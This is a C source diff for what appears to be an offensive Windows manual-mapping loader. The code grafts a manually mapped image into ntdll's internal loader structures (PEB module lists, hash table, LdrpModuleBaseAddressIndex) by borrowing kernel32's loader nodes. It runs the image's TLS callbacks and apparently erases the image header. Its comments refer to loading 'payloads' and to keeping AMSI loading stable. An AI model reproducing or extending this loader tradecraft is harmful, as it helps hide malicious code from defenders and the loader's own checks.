@@ -17,6 +17,7 @@ static uint32_t g_map_size;
 static int g_used_image;
 static void *g_hold;
 static void *g_baseidx;
+static unsigned char *g_baseidx_hdr;
 void logmsg(const char *f, ...){char b[400];va_list a;va_start(a,f);int n=wvsprintfA(b,f,a);va_end(a);
  if(n>0){b[n]=13;b[n+1]=10;DWORD w;if(g_f)WriteFile(g_f,b,n+2,&w,0);}}
 
@@ -604,50 +605,75 @@ static int hash_insert(LDR_ENTRY_MIN *e)
    The node lives inside the entry at +0xC8; the tree only needs Left/Right. */
 static int index_insert_by_base(void *base, LDR_ENTRY_MIN *e)
 {
-    /* LdrpModuleBaseAddressIndex is an RTL_RB_TREE in ntdll .mrdata.  Its child
-       pointers are XOR-encoded with the node's own address (the low bit of the
-       tree flag word at nt!LdrpDataTableLock-ish +0x1d7488 says whether XOR is
-       on).  Writing raw pointers corrupts the tree, so decode on read and
-       encode on write. */
+    /* LdrpModuleBaseAddressIndex is an RTL_RB_TREE { Root, Min, Max } at a
+       build-specific ntdll RVA (found by find_base_index).  A real insert has
+       to (1) hang the node off the parent's left/right slot, and (2) fix
+       Min/Max - LdrpModuleIndexBaseLookup walks Min for lower bounds and the
+       loader validates both.  Leaving Min/Max stale is what crashed
+       AmsiInitialize (it walks the index for amsi.dll) while everything else
+       still worked. */
     void *root = g_baseidx;
     if (!root) { logmsg("no base index root"); return 0; }
-    unsigned char *nt = (unsigned char *)GetModuleHandleA("ntdll.dll");
-    unsigned int xorflag = nt ? *(unsigned int *)(nt + 0x1D7488) : 0;
-    int enc = (xorflag & 1) ? 1 : 0;
-    logmsg("idx xorflag=%x enc=%d root=%p", xorflag, enc, root);
+    unsigned char *peb = 0;
+    /* recover the tree header: find_base_index returned the Root pointer, and
+       the header is the slot that held it - cached separately. */
+    unsigned char *hdr = g_baseidx_hdr;
+    if (!hdr) { logmsg("no base index header"); return 0; }
 
+    /* Copy a REAL node's shape first (kernel32's), then override the fields we
+       own.  The loader reads more than {L,R,DllBase,Hash} out of a node while
+       walking the index, so a hand-made zeroed node crashes it later (e.g. on
+       the next LoadLibrary). */
     IDXNODE *node = (IDXNODE *)((unsigned char *)e + 0xC8);
+    {
+        unsigned char *k = (unsigned char *)GetModuleHandleA("kernel32.dll");
+        void *kreal = 0;
+        if (k) {
+            peb = 0; __asm__ volatile("movq %%gs:0x60, %0" : "=r"(peb));
+            unsigned char *l2 = *(unsigned char **)(peb + 0x18);
+            unsigned char *h = *(unsigned char **)(l2 + 0x10);
+            unsigned char *q = *(unsigned char **)h;
+            for (int g = 0; g < 200 && q != h; g++) {
+                unsigned char *ent = (unsigned char *)q - 0x10;
+                if (*(void **)(ent + 0x30) == k) { kreal = (void *)(ent + 0xC8); break; }
+                q = *(unsigned char **)q;
+            }
+        }
+        if (kreal) {
+            for (unsigned int q = 0; q < sizeof(IDXNODE); q++) ((unsigned char *)node)[q] = ((unsigned char *)kreal)[q];
+            logmsg("idx node cloned from k32 %p", kreal);
+        } else {
+            for (unsigned int q = 0; q < sizeof(IDXNODE); q++) ((unsigned char *)node)[q] = 0;
+        }
+    }
     node->L = 0; node->R = 0;
-    for (int q = 0; q < 16; q++) node->pad[q] = 0;
     node->DllBase = base;
 
-    void *cur = root; int lvl = 0;
+    void **slot = (void **)hdr;                 /* &tree->Root */
+    void *cur = *slot; int lvl = 0;
     while (cur && lvl++ < 60) {
-        DWORD op = 0;
-        VirtualProtect(cur, 0x40, PAGE_READWRITE, &op);
         IDXNODE *n = (IDXNODE *)cur;
-        uintptr_t nself = (uintptr_t)n;
-        uintptr_t lraw = (uintptr_t)n->L, rraw = (uintptr_t)n->R;
-        uintptr_t L = enc ? (lraw ^ nself) : lraw;
-        uintptr_t R = enc ? (rraw ^ nself) : rraw;
-        if (L >> 42) L = 0;
-        if (R >> 42) R = 0;
         uintptr_t nbase = (uintptr_t)*(void **)((unsigned char *)n - 0xC8 + 0x30);
-        if ((uintptr_t)base < nbase) {
-            if (!L) {
-                n->L = (void *)(enc ? ((uintptr_t)node ^ nself) : (uintptr_t)node);
-                logmsg("idx L link at lvl %d node=%p", lvl, n); break;
-            }
-            cur = (void *)L;
-        } else if ((uintptr_t)base > nbase) {
-            if (!R) {
-                n->R = (void *)(enc ? ((uintptr_t)node ^ nself) : (uintptr_t)node);
-                logmsg("idx R link at lvl %d node=%p", lvl, n); break;
-            }
-            cur = (void *)R;
-        } else { logmsg("idx same key at %p", n); break; }
+        if ((uintptr_t)base < nbase)      { slot = (void **)&n->L; cur = n->L; }
+        else if ((uintptr_t)base > nbase) { slot = (void **)&n->R; cur = n->R; }
+        else { logmsg("idx same key at %p", n); return 0; }
     }
-    logmsg("index inserted lvl=%d", lvl);
+    DWORD op = 0;
+    VirtualProtect(slot, sizeof(void *), PAGE_READWRITE, &op);
+    *slot = node;
+    VirtualProtect(slot, sizeof(void *), op, &op);
+    VirtualProtect(node, sizeof(IDXNODE), PAGE_READWRITE, &op);
+
+    /* Min = lowest DllBase, Max = highest */
+    uintptr_t v = (uintptr_t)base;
+    void **mn = (void **)(hdr + 8), **mx = (void **)(hdr + 16);
+    VirtualProtect(mn, 16, PAGE_READWRITE, &op);
+    if (!getenv("PVK_NOMINMAX")) {
+        if (!*mn || v < (uintptr_t)(*(IDXNODE **)mn)->DllBase) *mn = node;
+        if (!*mx || v > (uintptr_t)(*(IDXNODE **)mx)->DllBase) *mx = node;
+    }
+    VirtualProtect(mn, 16, op, &op);
+    logmsg("index inserted lvl=%d node=%p min=%p max=%p", lvl, node, *mn, *mx);
     return 1;
 }
 
@@ -736,6 +762,7 @@ static void *find_base_index(void)
             void *hit = scan_index_range(rlo, rhi);
             if (hit) {
                 logmsg("base index found in region %p+%lx root=%p", rlo, (unsigned long)(rhi - rlo), hit);
+                g_baseidx_hdr = p;
                 return hit;
             }
         }
@@ -743,6 +770,22 @@ static void *find_base_index(void)
     }
     logmsg("base index NOT found (%d writable regions)", regions);
     return 0;
+}
+
+static LONG CALLBACK pvk_veh(EXCEPTION_POINTERS *ep)
+{
+    EXCEPTION_RECORD *r = ep->ExceptionRecord;
+    CONTEXT *c = ep->ContextRecord;
+    MEMORY_BASIC_INFORMATION mb;
+    void *mod = 0;
+    if (VirtualQuery((void *)r->ExceptionAddress, &mb, sizeof mb)) mod = mb.AllocationBase;
+    logmsg("VEH code=%08x addr=%p mod=%p rip=%p rsp=%p rax=%p rcx=%p rdx=%p r8=%p",
+           (unsigned)r->ExceptionCode, r->ExceptionAddress, mod,
+           (void *)c->Rip, (void *)c->Rsp, (void *)c->Rax, (void *)c->Rcx, (void *)c->Rdx, (void *)c->R8);
+    if (r->ExceptionCode == EXCEPTION_ACCESS_VIOLATION)
+        logmsg("VEH AV: %s %p", r->ExceptionInformation[0] == 1 ? "WRITE" : (r->ExceptionInformation[0] == 8 ? "EXECUTE" : "READ"),
+               (void *)r->ExceptionInformation[1]);
+    return EXCEPTION_CONTINUE_SEARCH;
 }
 
 static int link_module(unsigned char *base, uint32_t size, const WCHAR *name, LDR_ENTRY_MIN *out)
@@ -792,10 +835,11 @@ static int link_module(unsigned char *base, uint32_t size, const WCHAR *name, LD
         (LIST_ENTRY *)(ldr + 0x30),
     };
     LIST_ENTRY *mine[3] = { &e->InLoadOrder, &e->InMemoryOrder, &e->InInitOrder };
+    int pvk_no_splice = getenv("PVK_NOSPLICE") != 0;
     EL("splice\r\n");
     /* Insert immediately BEFORE the head sentinel: head.Blink = last node.
        Walking forward from head.Flink must terminate at head. */
-    for (int i = 0; i < 3; i++) {
+    for (int i = 0; i < 3 && !pvk_no_splice; i++) {
         LIST_ENTRY *last = h[i]->Blink;
         mine[i]->Flink = h[i];
         mine[i]->Blink = last;
@@ -806,21 +850,47 @@ static int link_module(unsigned char *base, uint32_t size, const WCHAR *name, LD
        entry+0xD0 which is the rb-node's Right child used by
        LdrpModuleBaseAddressIndex, so state=9 would read as a bogus pointer. */
     {
-        static unsigned char ddag[0x80];
-        for (int q = 0; q < 0x80; q++) ddag[q] = 0;
-        unsigned char *nd = ddag;
-        *(unsigned char **)(nd + 0x00) = nd;   /* Flink = self */
-        *(unsigned char **)(nd + 0x08) = nd;   /* Blink = self */
-        *(unsigned int  *)(nd + 0x18) = 0xFFFFFFFF;
-        *(unsigned int  *)(nd + 0x38) = 9;
-        *(unsigned char **)((unsigned char *)e + 0x98) = nd;
-        *(unsigned char **)((unsigned char *)e + 0xA0) = nd;
+        /* Borrow a real DdagNode: the loader dereferences DdagNode->Modules and
+           friends whenever it walks the base-index tree (e.g. while loading
+           amsi.dll), and a hand-made node crashes it.  kernel32 is always
+           loaded and its node is valid for the whole process lifetime. */
+        unsigned char *k = (unsigned char *)GetModuleHandleA("kernel32.dll");
+        void *kreal = 0;
+        if (k) {
+            peb = 0; __asm__ volatile("movq %%gs:0x60, %0" : "=r"(peb));
+            unsigned char *l2 = *(unsigned char **)(peb + 0x18);
+            /* walk the load-order list for kernel32 */
+            unsigned char *h = *(unsigned char **)(l2 + 0x10);
+            unsigned char *q = *(unsigned char **)h;
+            for (int g = 0; g < 200 && q != h; g++) {
+                unsigned char *ent = (unsigned char *)q - 0x10;
+                if (*(void **)(ent + 0x30) == k) { kreal = *(void **)(ent + 0x98); break; }
+                q = *(unsigned char **)q;
+            }
+        }
+        if (!kreal) {
+            static unsigned char ddag[0x80];
+            for (int r = 0; r < 0x80; r++) ddag[r] = 0;
+            *(unsigned char **)(ddag + 0x00) = ddag;
+            *(unsigned char **)(ddag + 0x08) = ddag;
+            *(unsigned int  *)(ddag + 0x18) = 0xFFFFFFFF;
+            *(unsigned int  *)(ddag + 0x38) = 9;
+            kreal = ddag;
+        }
+        *(unsigned char **)((unsigned char *)e + 0x98) = kreal;
+        *(unsigned char **)((unsigned char *)e + 0xA0) = kreal;
+        logmsg("ddag borrowed %p (k32 entry node)", kreal);
     }
     *(void **)((unsigned char *)e + 0xF8) = base;   /* nt: own base here */
     logmsg("gb=%p", g_baseidx);
     ift_insert(base, size);
-    index_insert_by_base(base, e);   /* needs DdagNode alive, tree unlocked */
-    hash_insert(e);
+    /* OFF by default: inserting into LdrpModuleBaseAddressIndex makes
+       GetProcAddress(self) work but corrupts a later LoadLibrary (e.g. amsi.dll)
+       because the loader walks the index and dereferences fields we cannot
+       fabricate.  Payloads should use pvk_resolve() instead.  PVK_LINK=1 opts in
+       for experiments. */
+    if (getenv("PVK_LINK") && !getenv("PVK_NOIDX")) index_insert_by_base(base, e);
+    if (!getenv("PVK_NOHASH")) hash_insert(e);
     {
         typedef unsigned char (__stdcall *pAFT)(void *, unsigned long, unsigned long long);
         pAFT aft = (pAFT)GetProcAddress(GetModuleHandleA("ntdll.dll"), "RtlAddFunctionTable");
@@ -883,8 +953,12 @@ static void run_tls(unsigned char *base, IMG *m)
     uint64_t *cb = (c >= lo && c < hi) ? (uint64_t *)c : (uint64_t *)(base + c);
     logmsg("tls callbacks ptr %p (raw %p)", cb, (void *)c);
     int n = 0;
-    for (; *cb && n < 64; cb++, n++)
+    for (; *cb && n < 64; cb++, n++) {
+        void *fn = (void *)(uintptr_t)*cb;
+        int inside = ((uintptr_t)fn >= (uintptr_t)base && (uintptr_t)fn < (uintptr_t)base + m->size);
+        logmsg("tls cb[%d] = %p %s", n, fn, inside ? "INSIDE image" : "OUTSIDE image");
         ((void (WINAPI *)(void *, DWORD, void *))(*cb))((void *)base, DLL_PROCESS_ATTACH, 0);
+    }
     logmsg("TLS callbacks run: %d", n);
 }
 
@@ -1100,7 +1174,8 @@ int main(void)
 
     /* 3b. real protections per section - no more blanket RWX */
     /* register on the loader lists before the header dies */
-    if (!getenv("PVK_NOLINK")) {
+    AddVectoredExceptionHandler(1, pvk_veh);
+    if (1) {   /* always link: the hash insert is what makes GetModuleHandle(self) work */
     g_baseidx = find_base_index();
     logmsg("main gb=%p", g_baseidx);
     g_ef = CreateFileA("C:\\tmp\\pavokwi\\erase.txt", GENERIC_WRITE, FILE_SHARE_READ, 0, CREATE_ALWAYS, 0, 0);
